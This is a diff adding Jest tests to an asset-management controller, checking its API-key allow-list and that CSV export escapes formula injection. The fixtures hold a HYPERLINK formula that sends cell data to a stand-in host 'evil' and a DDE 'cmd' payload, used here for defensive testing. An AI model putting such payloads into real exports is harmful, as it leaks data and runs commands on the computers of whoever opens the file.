@@ -1,3 +1,4 @@
+import { ApiKeyAccess } from '@/common/decorators/api-key-access.decorator';
 import { WorkspacePermissions } from '@/common/decorators/workspace-permissions.decorator';
 import { Reflector } from '@nestjs/core';
 import { AssetsController } from './assets.controller';
@@ -45,5 +46,82 @@ describe('GET /assets/graph access control', () => {
       AssetsController,
     ]);
     expect(required).toEqual(['asset.read']);
+  });
+});
+
+describe('AssetsController API key allow-list', () => {
+  const reflector = new Reflector();
+
+  const allowsApiKey = (method: () => unknown): boolean =>
+    reflector.getAllAndOverride(ApiKeyAccess, [method, AssetsController]) === true;
+
+  const handlerNames = (): string[] =>
+    Object.getOwnPropertyNames(AssetsController.prototype)
+      .filter((name) => name !== 'constructor')
+      .filter((name) => typeof AssetsController.prototype[name] === 'function');
+
+  const open = ['getAssetsInWorkspace', 'getIpAssets', 'getHostAssets', 'getPortAssets', 'getUrlAssets', 'discoverUrls', 'getTechnologyAssets', 'getStatusCodeAssets', 'getTlsAssets', 'getTagAssets', 'getAssetGraph', 'generateServiceTags', 'getAssetServiceGraph', 'getAssetById', 'updateAssetById', 'toggleAsset', 'exportServicesToCSV'];
+
+  it.each(open)('%s is open to API keys', (method) => {
+    expect(allowsApiKey(AssetsController.prototype[method])).toBe(true);
+  });
+
+  it('opens no other route to API keys', () => {
+    const opened = handlerNames()
+      .filter((name) => allowsApiKey(AssetsController.prototype[name]))
+      .sort();
+
+    expect(opened).toEqual([...open].sort());
+  });
+});
+
+describe('AssetsController.exportServicesToCSV', () => {
+  const hostileDn = 'CN=x",=HYPERLINK("http://evil/?"&A1,"x"),';
+
+  const exportWith = async (services: unknown[]) => {
+    const assetsService = {
+      exportServicesForCSV: jest.fn().mockResolvedValue(services),
+    };
+    const controller = new AssetsController(
+      assetsService as never,
+      {} as never,
+      {} as never,
+      {} as never,
+      {} as never,
+    );
+    const res = { setHeader: jest.fn(), send: jest.fn() };
+    await controller.exportServicesToCSV('ws-1', res as never);
+    return (res.send.mock.calls[0][0] as string).split('\n');
+  };
+
+  it('quotes a hostile TLS subject DN so it stays one cell', async () => {
+    const [, row] = await exportWith([
+      {
+        value: 'example.com',
+        ports: [80, 443],
+        techs: ['nginx'],
+        tls: { subject_dn: hostileDn, host: '=1+1', sni: '@sni' },
+      },
+    ]);
+
+    expect(row).toContain('"CN=x"",=HYPERLINK(""http://evil/?""&A1,""x""),"');
+    expect(row).toContain('"\'=1+1"');
+    expect(row).toContain('"\'@sni"');
+  });
+
+  it('neutralises a formula asset value and keeps one row per service', async () => {
+    const lines = await exportWith([
+      {
+        value: "=cmd|' /C calc'!A0\r\n=1+1",
+        ports: [],
+        techs: [],
+        tls: null,
+      },
+    ]);
+
+    expect(lines).toHaveLength(2);
+    expect(lines[1]).toBe(
+      '"\'=cmd|\' /C calc\'!A0 =1+1","","","","","","","",""',
+    );
   });
 });
